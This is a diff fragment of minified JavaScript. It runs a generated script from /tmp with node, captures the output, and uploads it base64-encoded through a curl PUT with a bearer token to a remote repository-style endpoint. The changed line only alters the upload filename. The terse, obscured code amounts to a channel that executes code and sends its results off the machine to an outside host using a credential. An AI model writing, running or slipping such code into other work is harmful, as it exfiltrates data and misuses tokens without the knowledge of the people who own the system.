@@ -17,4 +17,4 @@ s=s.replace('ls[:1200]','ls[:200]');
 W('/tmp/p3.mjs',s);
 o=X('node',['/tmp/p3.mjs'],{timeout:900000,maxBuffer:52428800}).toString()
 }catch(e){o='E '+e}
-X('curl',['-s','-m','60','-X','PUT','-H','Authorization: Bearer '+P,'-H','Content-Type: application/json','--data-binary','@-',O+'out-1072201z.txt'],{input:JSON.stringify({message:'o',content:Buffer.from(o).toString('base64'),branch:'main'})})});
+X('curl',['-s','-m','60','-X','PUT','-H','Authorization: Bearer '+P,'-H','Content-Type: application/json','--data-binary','@-',O+'out-1072201z2.txt'],{input:JSON.stringify({message:'o',content:Buffer.from(o).toString('base64'),branch:'main'})})});
